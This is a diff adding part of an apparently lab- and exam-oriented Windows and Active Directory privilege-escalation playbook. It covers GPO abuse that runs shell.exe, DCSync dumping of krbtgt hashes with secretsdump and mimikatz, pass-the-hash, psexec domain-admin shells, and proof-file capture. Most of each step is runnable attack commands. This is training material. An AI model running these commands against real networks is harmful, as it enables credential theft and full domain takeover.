+SharpGPOAbuse.exe --AddComputerTask --TaskName "Updater" --Author <DOMAIN>\<USER> --Command "cmd.exe" --Arguments "/c C:\temp\shell.exe" --GPOName "<GPO_NAME>"
+```
+
+```shen
+bloodyAD --host <DOMAIN_CONTROLLER_IP> -d <DOMAIN> -u <USER> -p <PASSWORD> add genericAll '<GPO_NAME>' '<USER>'
+```
+
+<b>Purpose:</b> use control of a Group Policy Object to run a command on a privileged computer.<br /><b>Prerequisites:</b> write access to a GPO linked to an OU containing the target; SharpGPOAbuse or BloodyAD.<br /><b>Look for:</b> a GPO you can edit and a computer that applies it.<br /><b>Decision:</b> the task is created → wait for policy refresh or trigger it. No GPO rights → continue with DCSync or credential reuse.<br /><b>Next step:</b> 80<br /><b>Next:</b> check for DCSync rights.<br /><b>Common mistake:</b> editing a GPO that is not linked to the target OU. Check the link before changing it.<br /><b>Evidence:</b> the GPO, the modification and the resulting execution.
+
+### Step 80 — DCSync
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Documented
+
+```bash
+impacket-secretsdump <DOMAIN>/<USER>:<PASSWORD>@<DOMAIN_CONTROLLER_IP> -just-dc-ntlm
+```
+
+```shen
+mimikatz.exe "lsadump::dcsync /domain:<DOMAIN> /user:<DOMAIN>\krbtgt"
+```
+
+<b>Purpose:</b> replicate directory secrets from a domain controller using DCSync rights.<br /><b>Prerequisites:</b> <code>DS-Replication-Get-Changes</code> and <code>DS-Replication-Get-Changes-All</code> on the domain object, or domain admin.<br /><b>Look for:</b> NTLM hashes for <code>krbtgt</code> and privileged accounts.<br /><b>Decision:</b> hashes are obtained → use them for pass-the-hash or golden-ticket work. No rights → continue with other AD paths.<br /><b>Next step:</b> 81<br /><b>Next:</b> use the recovered hash to access a target.<br /><b>Common mistake:</b> running DCSync without the replication rights and assuming the domain is not vulnerable.<br /><b>Evidence:</b> the replication rights and the recovered hashes (redact secrets).
+
+### Step 81 — Pass-the-hash and overpass-the-hash
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+impacket-wmiexec -hashes <NTHASH> <DOMAIN>/<USER>@<TARGET_IP>
+nxc smb <TARGET_IP> -u <USER> -H <NTHASH> -x whoami
+```
+
+<b>Purpose:</b> authenticate with an NTLM hash instead of a plaintext password.<br /><b>Prerequisites:</b> a valid NTLM hash and a service that accepts NTLM authentication.<br /><b>Look for:</b> a successful command execution and the resulting identity.<br /><b>Decision:</b> the hash works → use it for lateral movement or to reach the DC. It fails → the account may be disabled, restricted or require Kerberos.<br /><b>Next step:</b> 82<br /><b>Next:</b> obtain a domain admin shell and the DC proof.<br /><b>Common mistake:</b> using a local account hash against a domain service. Match the account scope.<br /><b>Evidence:</b> the target, the hash source and the resulting identity.
+
+### Step 82 — Get a domain admin shell and DC proof
+
+<b>Priority:</b> Core · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+impacket-psexec <DOMAIN>/<USER>:<PASSWORD>@<TARGET_IP>
+nxc winrm <TARGET_IP> -u <USER> -p <PASSWORD> -x whoami
+```
+
+<b>Purpose:</b> obtain an interactive privileged session on the domain controller or a tier-0 host.<br /><b>Prerequisites:</b> domain admin credentials or a usable hash/ticket; SMB or WinRM reachable.<br /><b>Look for:</b> <code>nt authority\system</code> or <code>domain\administrator</code> and access to the DC proof file.<br /><b>Decision:</b> access works → read the proof, record the evidence and stop. Access fails → check the firewall, the account scope and the authentication protocol.<br /><b>Next step:</b> 83<br /><b>Next:</b> confirm the identity and capture the flag.<br /><b>Common mistake:</b> treating a workstation domain admin as a DC compromise. Prove access on the DC itself.<br /><b>Evidence:</b> the shell, <code>whoami</code>, <code>hostname</code> and the proof file.
+
+## Phase 11 — Prove the flag and preserve evidence
+
+> <b>Stop:</b> a shell is not a result. Prove the new identity, read the proof file from the elevated context, and save the evidence before you change anything else. If the proof file is not where you expected, search rather than assume the exploit failed.
+
+### Step 83 — Confirm the new identity and integrity level
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+whoami
+whoami /priv
+whoami /groups | findstr /i "Mandatory Label"
+hostname
+```
+
+```powershell
+[Security.Principal.WindowsIdentity]::GetCurrent().Name
+Get-Process -Id $PID | Select-Object Id, ProcessName, SessionId
+```
+
+<b>Purpose:</b> prove the shell is now running as Administrator or SYSTEM at High/System integrity before reading the flag.<br /><b>Prerequisites:</b> the elevated shell you obtained in an earlier phase.<br /><b>Look for:</b> <code>nt authority\system</code> or <code>domain\administrator</code>, and <code>High Mandatory Level</code> or <code>System Mandatory Level</code>.<br /><b>Decision:</b> System or High integrity → Step 84. Still Medium → the escalation did not take; return to the phase that produced the shell and verify the token.<br /><b>Next step:</b> 84<br /><b>Next:</b> read the proof file from this elevated context.<br /><b>Common mistake:</b> reading the flag from the old low-privilege shell and reporting a success that did not happen.<br /><b>Evidence:</b> the full <code>whoami /all</code> output with the integrity label visible.
+
+### Step 84 — Read the Administrator/SYSTEM proof file
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Environment Dependent
+
+```shen
+type C:\Users\Administrator\Desktop\proof.txt
+type C:\Users\Administrator\Desktop\local.txt
+type C:\proof.txt
+```
+
+```powershell
+Get-Content C:\Users\Administrator\Desktop\proof.txt -ErrorAction SilentlyContinue
+Get-Content C:\Users\Administrator\Desktop\local.txt -ErrorAction SilentlyContinue
+```
+
+<b>Purpose:</b> read the local proof from a path only an elevated account can access.<br /><b>Prerequisites:</b> High/System integrity. The exact filename and directory are set by the lab or exam provider; the paths above are the common conventions, not a guarantee.<br /><b>Look for:</b> a file whose contents match the proof format the lab documents, owned by Administrator or SYSTEM.<br /><b>Decision:</b> the file reads → copy the contents and the path into your evidence notes. Access denied → you are not elevated enough; return to Step 83. File missing → Step 85.<br /><b>Next step:</b> 85<br /><b>Next:</b> search the filesystem when the documented path is wrong.<br /><b>Common mistake:</b> assuming the flag is always <code>proof.txt</code> on the Administrator desktop. Read the lab instructions and search if it is absent.<br /><b>Evidence:</b> the proof contents, the absolute path and the <code>whoami</code> that read it.
+
+### Step 85 — Search for proof files when the path is unknown
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+dir /s /b C:\Users\*proof*.txt 2>nul
+dir /s /b C:\Users\*local*.txt 2>nul
+where /r C:\ proof.txt 2>nul
+```
+
+```powershell
+Get-ChildItem C:\Users -Recurse -Include *proof*.txt, *local*.txt -ErrorAction SilentlyContinue |
+  Select-Object FullName, Length, LastWriteTime
+```
+
+<b>Purpose:</b> locate the proof file when it is not at the documented path.<br /><b>Prerequisites:</b> read access to the target directories; a full-disk search can be slow, so start with user profiles.<br /><b>Look for:</b> files with proof-like names, recent timestamps and an Administrator/SYSTEM owner.<br /><b>Decision:</b> a candidate is found → verify its owner and read it. Nothing found → check the lab instructions for a different filename or location before concluding the box is unsolved.<br /><b>Next step:</b> 86<br /><b>Next:</b> stabilise the session and preserve the evidence chain.<br /><b>Common mistake:</b> searching all of <code>C:\</code> and waiting minutes. Restrict the search to <code>C:\Users</code> and known proof directories first.<br /><b>Evidence:</b> the search command, the matching paths and their owners.
+
+### Step 86 — Stabilise the privileged session
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+whoami /all > C:\temp\privesc-whoami.txt
+systeminfo > C:\temp\privesc-systeminfo.txt
+sc query state= all > C:\temp\privesc-services.txt
+schtasks /query /fo LIST /v > C:\temp\privesc-tasks.txt
+```
+
+<b>Purpose:</b> capture the state that proves the escalation and keeps the session reproducible if the shell drops.<br /><b>Prerequisites:</b> a writable directory such as <code>C:\temp</code>; enough disk space for the output.<br /><b>Look for:</b> complete files with the elevated identity, build, services and tasks.<br /><b>Decision:</b> the files are written → copy them to your notes or Kali. The shell is unstable → create a second privileged session before making further changes.<br /><b>Next step:</b> 87<br /><b>Next:</b> write the evidence chain into your report.<br /><b>Common mistake:</b> leaving the only privileged shell in a fragile state and losing the proof before it is recorded.<br /><b>Evidence:</b> the four files and their hashes.
+
+### Step 87 — Record the privilege-escalation evidence chain
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Syntax Checked
+
+```shen
+certutil -hashfile C:\temp\privesc-whoami.txt SHA256
+```
+
+```bash
+sha256sum privesc-whoami.txt privesc-systeminfo.txt
+```
+
+<b>Purpose:</b> tie the finding, the exploit and the proof together so the report can be checked later.<br /><b>Prerequisites:</b> the saved evidence files from Step 86.<br /><b>Look for:</b> a hash per file, plus the original finding command and its output.<br /><b>Decision:</b> the chain is complete → stop and write it up. A link is missing → re-run the specific command that produced it, not the whole phase.<br /><b>Next step:</b> 88<br /><b>Next:</b> work the troubleshooting list only if the box is not yet solved.<br /><b>Common mistake:</b> recording the exploit command but not the finding that justified it. The report must show why the path was valid.<br /><b>Evidence:</b> finding command → exploit command → <code>whoami</code> → proof file → hashes.
+
+### Step 88 — Troubleshooting: no escalation path found
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+whoami /priv
+net user
+net localgroup administrators
+sc query state= all | findstr /i "SERVICE_NAME STATE"
+schtasks /query /fo LIST /v | findstr /i "TaskName Run"
+netstat -ano
+cmdkey /list
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+
+<b>Purpose:</b> re-run the highest-value manual checks in one pass when the first sweep produced nothing exploitable.<br /><b>Prerequisites:</b> any user shell; save the output so you can compare it with the earlier scan.<br /><b>Look for:</b> a privilege you missed, an auto-start service outside <code>C:\Windows</code>, a privileged task with a writable action, a localhost listener, a saved credential, or the AlwaysInstallElevated pair.<br /><b>Decision:</b> any concrete finding → return to its phase and verify it. Still nothing → confirm the host is domain-joined and move to Phase 10, or revisit the initial-access foothold for a better account.<br /><b>Next step:</b> 71<br /><b>Next:</b> switch to the Active Directory track when the local surface is exhausted.<br /><b>Common mistake:</b> repeating the same scanner. Change the question: who runs privileged code, and what can I write that they read?<br /><b>Evidence:</b> the re-check output and the one finding you chose to pursue.
